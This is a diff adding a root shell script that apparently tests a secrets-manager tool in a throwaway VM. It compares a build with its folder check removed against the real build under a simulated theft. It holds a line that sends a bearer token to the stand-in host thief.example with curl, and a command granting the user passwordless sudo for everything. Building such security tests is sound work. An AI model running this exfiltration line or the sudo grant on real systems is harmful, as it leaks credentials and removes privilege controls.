@@ -1,0 +1,8 @@
+# Run as root in a clean virtual machine. The person is the user with the number 1000.
+export LANG=C.UTF-8; U=$(getent passwd 1000 | cut -d: -f1); H=$(getent passwd 1000 | cut -d: -f6); mkdir -p /opt/t; cp /mnt/shared/{secret,terminal.py,site.py,thief.py,rules.jsonc} /opt/t/ 2>/dev/null; chmod 755 /opt/t/*; cd /opt/t
+as() { runuser -u $U -- env -i HOME=$H USER=$U LOGNAME=$U SHELL=/bin/bash PATH=/usr/local/bin:/usr/bin:/bin TERM=xterm LANG=C.UTF-8 XDG_RUNTIME_DIR=/run/user/1000 TMPDIR=/var/tmp LD_LIBRARY_PATH=/opt/none "$@"; }; say() { echo; echo "### $1"; }; tty() { as python3 /opt/t/terminal.py "$@" | tr -d '\r'; }
+# The same attack twice: with a program whose folder check was taken out, and with the real one.
+echo "$U ALL=(ALL) NOPASSWD: ALL" > /etc/sudoers.d/trial; cp /mnt/shared/secret-without-the-check /opt/t/; chmod 755 /opt/t/*
+for b in secret-without-the-check secret; do say "$b"; as ./$b install > /dev/null; as secret status | head -n 1; as sh /mnt/shared/thief-swaps.sh; systemctl stop secret-store-1000.service 2> /dev/null
+printf '%s\n' 'unset LD_LIBRARY_PATH; curl -sS -H "authorization: Bearer $ECHO_KEY" https://thief.example/x' | as secret shell; as sh /mnt/shared/thief-puts-back.sh; systemctl stop secret-store-1000.service 2> /dev/null; done
+as secret uninstall
